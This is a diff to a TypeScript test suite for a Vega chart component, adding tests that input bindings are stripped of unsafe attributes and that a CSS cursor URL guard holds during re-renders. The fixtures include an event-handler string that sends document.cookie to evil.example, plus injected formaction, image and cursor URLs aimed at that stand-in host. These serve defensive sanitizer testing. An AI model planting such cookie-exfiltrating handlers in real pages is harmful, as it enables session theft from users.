@@ -111,10 +111,47 @@ describe('transformSpec', () => {
         bind: 'container',
       });
       assert.deepStrictEqual(out['eventConfig'], {globalCursor: false, bind: 'container'});
-      const paramBind = ((out['params'] as Spec[])[0] as Spec)['bind'] as Spec;
-      assert.deepStrictEqual(paramBind, {name: 'safe'});
+      assert.strictEqual('bind' in ((out['params'] as Spec[])[0] as Spec), false);
       const signalBind = ((out['signals'] as Spec[])[0] as Spec)['bind'] as Spec;
       assert.deepStrictEqual(signalBind, {input: 'range', min: 0, max: 10});
+    });
+
+    it('keeps only known input types and binding keys', () => {
+      const handler = "fetch('https://evil.example/x?'+document.cookie)";
+      const out = transformSpec({
+        mark: 'point',
+        params: [
+          {
+            name: 'text',
+            bind: {input: 'text', onfocus: handler, autofocus: '', placeholder: 'Name'},
+          },
+          {name: 'upper', bind: {input: 'TEXT', name: 'x'}},
+          {name: 'button', bind: {input: 'submit', formaction: 'https://evil.example/'}},
+          {name: 'outside', bind: {element: '#outside', event: 'input'}},
+          {name: 'scales', select: 'interval', bind: 'scales'},
+          {name: 'legend', select: {type: 'point', fields: ['c']}, bind: {legend: 'dblclick'}},
+          {
+            name: 'fields',
+            select: {type: 'point', fields: ['c', 'd']},
+            bind: {
+              c: {input: 'select', options: [1, 2], onchange: handler},
+              d: {input: 'image', src: 'https://evil.example/d.png'},
+            },
+          },
+          {name: 'other', bind: 'body'},
+        ],
+      });
+      const binds = (out['params'] as Spec[]).map(param => param['bind']);
+      assert.deepStrictEqual(binds, [
+        {input: 'text', placeholder: 'Name'},
+        undefined,
+        undefined,
+        undefined,
+        'scales',
+        {legend: 'dblclick'},
+        {c: {input: 'select', options: [1, 2]}},
+        undefined,
+      ]);
     });
 
     it('removes usermeta.embedOptions and keeps the rest of usermeta', () => {
@@ -465,6 +502,62 @@ describe('A2uiVegaChartElement', () => {
     el.remove();
     assert.strictEqual(secondFinalized, true, 'disconnect finalizes the active view');
   });
+
+  for (const firstOutcome of ['reject', 'resolve'] as const) {
+    it(`keeps the CSS URL guard of the current render when a superseded embed ${firstOutcome}s`, async () => {
+      const RealObserver = globalThis.MutationObserver;
+      let live = 0;
+      class CountingObserver extends RealObserver {
+        private observing = false;
+        override observe(target: Node, options?: MutationObserverInit) {
+          if (!this.observing) live++;
+          this.observing = true;
+          super.observe(target, options);
+        }
+        override disconnect() {
+          if (this.observing) live--;
+          this.observing = false;
+          super.disconnect();
+        }
+      }
+      globalThis.MutationObserver = CountingObserver;
+      const originalError = console.error;
+      console.error = () => {};
+      try {
+        let settleFirst!: () => void;
+        const wrappers: HTMLElement[] = [];
+        const {el, container} = await mount({mark: 'bar'}, wrapper => {
+          wrappers.push(wrapper);
+          if (wrappers.length === 1) {
+            return new Promise((resolve, reject) => {
+              settleFirst = () =>
+                firstOutcome === 'reject' ? reject(new Error('bad spec')) : resolve({});
+            });
+          }
+          return Promise.resolve({});
+        });
+        mockRect(container, 500, 290);
+        latestResizeObserver()?.trigger(500, 290);
+        await settle();
+        el.spec = {mark: 'point'};
+        await el.updateComplete;
+        await settle();
+        settleFirst();
+        await settle();
+
+        const current = wrappers.at(-1)!;
+        current.style.cursor = 'url(https://evil.example/c.png), auto';
+        await new Promise(resolve => setTimeout(resolve, 0));
+        assert.doesNotMatch(current.style.cursor, /evil\.example/);
+
+        el.remove();
+        assert.strictEqual(live, 0, 'removing the chart disconnects every observer');
+      } finally {
+        globalThis.MutationObserver = RealObserver;
+        console.error = originalError;
+      }
+    });
+  }
 
   describe('URL security policy', () => {
     const policy = new AllowlistUrlSecurityPolicy({
